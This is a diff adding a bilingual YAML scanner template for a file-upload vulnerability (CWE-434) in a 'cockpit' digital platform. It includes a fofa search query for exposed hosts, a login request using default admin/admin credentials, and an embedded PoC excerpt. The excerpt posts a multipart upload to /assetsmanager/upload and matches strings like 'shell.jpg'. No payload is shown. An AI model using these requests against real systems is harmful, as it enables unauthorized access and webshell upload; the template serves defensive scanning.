@@ -1,0 +1,159 @@
+Id:
+VulnIde: 'vuln-Tss-5108'
+Name: 'cockpit数字平台upload文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/auth/login?to=/'
+    Headers: |-
+      User-Agent: Mozilla/5.0
+    PostData: |-
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/auth/check'
+    Headers: |-
+      Content-Type: application/json
+      User-Agent: Mozilla/5.0
+    PostData: |-
+      {"auth":{"user":"admin","password":"admin"},"csfr":"{{csrf}}"}
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cockpit数字平台upload文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3Ecockpit 数字平台 upload 文件上传漏洞%3C/h1%3E
+  %3Ch3%3E漏洞描述%3C/h3%3E
+  %3Cp%3Ecockpit 数字平台 upload 文件上传漏洞,攻击者可通过此漏洞上传恶意脚本文件，对服务器的正常运行造成安全威胁！%3C/p%3E
+  %3Ch3%3E漏洞复现%3C/h3%3E
+  %3Cp%3E1、fofa%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Etitle="Authenticate Please!"
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718528026201763.png" alt="image"%3E%3Cbr%3E
+  2、部分界面如下%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240616/1718528026324893.png" alt="image"%3E%3Cbr%3E
+  3、隐患url，验证如下%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eid: cockpit-shuzi-upload-fileupload
+  info:
+   name: cockpit-shuzi-upload-fileupload
+   author: unknow
+   severity: high
+   description: cockpit 数字平台 upload 存在文件上传漏洞。
+   tags: cockpit,fileupload
+   metadata:
+   fofa-qeury: title="Authenticate Please!"
+  http:
+   - raw:
+   - | 
+   GET /auth/login?to=/ HTTP/1.1
+   Host: 
+   User-Agent: Mozilla/5.0
+   - | 
+   POST /auth/check HTTP/1.1
+   Host: 
+   Content-Type: application/json
+   User-Agent: Mozilla/5.0 
+   {"auth":{"user":"admin","password":"admin"},"csfr":"{{csrf}}"} 
+   - | 
+   POST /assetsmanager/upload HTTP/1.1
+   Host: 
+   Content-Type: multipart/form-data; boundary=---------------------------36D28FBc36bd6feE7Fb3
+   Cookie: {{cookie}}
+   User-Agent:
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-7148）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107148
+  https://www.yuque.com/lemonlove7/wiki/xfnsu4osqcchen4y
+  https://www.yuque.com/lemonlove7/wiki/xfnsu4osqcchen4y%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718528026201763.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cockpit数字平台upload文件上传漏洞
+    Description: |
+      【语料描述】cockpit数字平台upload文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3Ecockpit 数字平台 upload 文件上传漏洞%3C/h1%3E
+      %3Ch3%3E漏洞描述%3C/h3%3E
+      %3Cp%3Ecockpit 数字平台 upload 文件上传漏洞,攻击者可通过此漏洞上传恶意脚本文件，对服务器的正常运行造成安全威胁！%3C/p%3E
+      %3Ch3%3E漏洞复现%3C/h3%3E
+      %3Cp%3E1、fofa%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Etitle="Authenticate Please!"
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718528026201763.png" alt="image"%3E%3Cbr%3E
+      2、部分界面如下%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240616/1718528026324893.png" alt="image"%3E%3Cbr%3E
+      3、隐患url，验证如下%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eid: cockpit-shuzi-upload-fileupload
+      info:
+       name: cockpit-shuzi-upload-fileupload
+       author: unknow
+       severity: high
+       description: cockpit 数字平台 upload 存在文件上传漏洞。
+       tags: cockpit,fileupload
+       metadata:
+       fofa-qeury: title="Authenticate Please!"
+      http:
+       - raw:
+       - | 
+       GET /auth/login?to=/ HTTP/1.1
+       Host: 
+       User-Agent: Mozilla/5.0
+       - | 
+       POST /auth/check HTTP/1.1
+       Host: 
+       Content-Type: application/json
+       User-Agent: Mozilla/5.0 
+       {"auth":{"user":"admin","password":"admin"},"csfr":"{{csrf}}"} 
+       - | 
+       POST /assetsmanager/upload HTTP/1.1
+       Host: 
+       Content-Type: multipart/form-data; boundary=---------------------------36D28FBc36bd6feE7Fb3
+       Cookie: {{cookie}}
+       User-Agent:
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-7148）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-7148)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-7148). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
